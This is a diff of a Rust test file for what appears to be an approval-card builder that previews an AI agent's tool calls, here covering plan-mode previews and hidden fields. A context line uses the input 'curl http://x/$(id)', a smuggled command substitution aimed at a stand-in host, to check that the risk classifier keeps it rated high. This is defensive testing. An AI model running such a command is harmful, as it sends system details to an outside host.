@@ -76,3 +76,17 @@ fn what_the_shell_rules_ask_about_is_never_shown_as_unknown() {
     // Never lowered: the classifier's own high stands.
     assert_eq!(build_card(&command("curl http://x/$(id)")).risk.level, "high");
 }
+
+#[test]
+fn the_card_of_a_plan_shows_the_plan_as_it_reads() {
+    let detail = serde_json::json!({ "plan": "1. Read\n2. Delete the tables", "planFilePath": "/tmp/plan.md" }).to_string();
+    let mut view = confirm(&detail);
+    view.tool = "ExitPlanMode".to_string();
+    let card = build_card(&view);
+    assert_eq!(card.preview.text, "1. Read\n2. Delete the tables");
+    assert_eq!(card.preview.hidden_field_count, 1);
+    assert!(card.preview.full_input_is_detail || card.preview.full_input.contains("planFilePath"));
+    // Only that tool's card: another input with a plan reads whole.
+    view.tool = "Bash".to_string();
+    assert!(build_card(&view).preview.text.contains("planFilePath"));
+}
